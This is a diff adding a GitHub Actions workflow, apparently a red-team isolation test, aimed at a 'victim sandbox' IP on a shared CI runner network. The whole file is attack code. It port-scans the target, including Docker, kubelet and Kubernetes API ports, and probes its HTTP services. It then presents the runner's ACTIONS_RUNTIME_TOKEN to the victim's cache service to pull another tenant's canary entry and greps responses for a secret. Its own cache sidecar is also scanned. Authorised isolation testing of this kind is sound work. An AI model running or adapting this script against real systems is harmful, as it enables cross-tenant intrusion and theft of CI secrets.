@@ -1,0 +1,40 @@
+name: zz-redteam-net
+on:
+  push:
+    branches: [redteam/net]
+  workflow_dispatch: {}
+jobs:
+  net:
+    runs-on: modal-ubuntu-24.04
+    steps:
+      - name: reach-victim-sandbox
+        shell: bash
+        run: |
+          set +e
+          T=172.20.36.16
+          echo "== my addrs =="; (ip -4 addr show 2>/dev/null | grep -E 'inet ') || hostname -I
+          echo "== ICMP to $T =="; ping -c2 -W2 "$T" 2>&1 | tail -3
+          echo "== TCP connect (this host only) =="
+          for p in 22 53 80 443 3000 5000 6443 8080 8443 9100 10250 2375 2376; do
+            timeout 3 bash -c "echo > /dev/tcp/$T/$p" 2>/dev/null && echo "port $p: OPEN" || echo "port $p: closed/filtered"
+          done
+          echo "== HTTP probes =="
+          for u in "http://$T:3000/" "http://$T/" "http://$T:8080/" "https://$T/"; do
+            echo "--- $u"; timeout 6 curl -skS -m 5 -o /dev/null -w "http=%{http_code} time=%{time_total}\n" "$u" 2>&1 | head -2
+          done
+          echo "== pull victim-canary via victim sidecar if cache:3000 reachable =="
+          timeout 8 curl -skS -m 6 -X POST "http://$T:3000/twirp/github.actions.results.api.v1.CacheService/GetCacheEntryDownloadURL" \
+            -H "Authorization: Bearer $ACTIONS_RUNTIME_TOKEN" -H "Content-Type: application/json" \
+            -d '{"key":"victim-canary-v1","restore_keys":["victim-"],"version":"deadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef"}' \
+            -w "\n<<HTTP %{http_code}>>\n" 2>&1 | head -12
+          echo "== grep any response for canary =="
+          GOT=$(for u in "http://$T:3000/" "http://$T/" "http://$T:8080/"; do timeout 6 curl -skS -m5 "$u" 2>/dev/null; done | grep -o 'RTCANARY[A-Za-z0-9-]*' | head -1)
+          echo "VICTIM SECRET CANARY VIA NETWORK: $([ -n "$GOT" ] && echo "YES ($GOT)" || echo "NO / unreachable")"
+      - name: own-sidecar-bazel-port-check
+        shell: bash
+        run: |
+          set +e
+          echo "== my own cache sidecar extra ports (unauth bazel cache defense-in-depth) =="
+          CIP=$(getent hosts cache 2>/dev/null | awk '{print $1}'); echo "cache -> ${CIP:-unresolved}"
+          for p in 3000 8080 9090 9092 8980 1080 50051; do timeout 3 bash -c "echo > /dev/tcp/${CIP:-127.0.0.1}/$p" 2>/dev/null && echo "cache:$p OPEN" || echo "cache:$p closed"; done
+          echo "DONE"
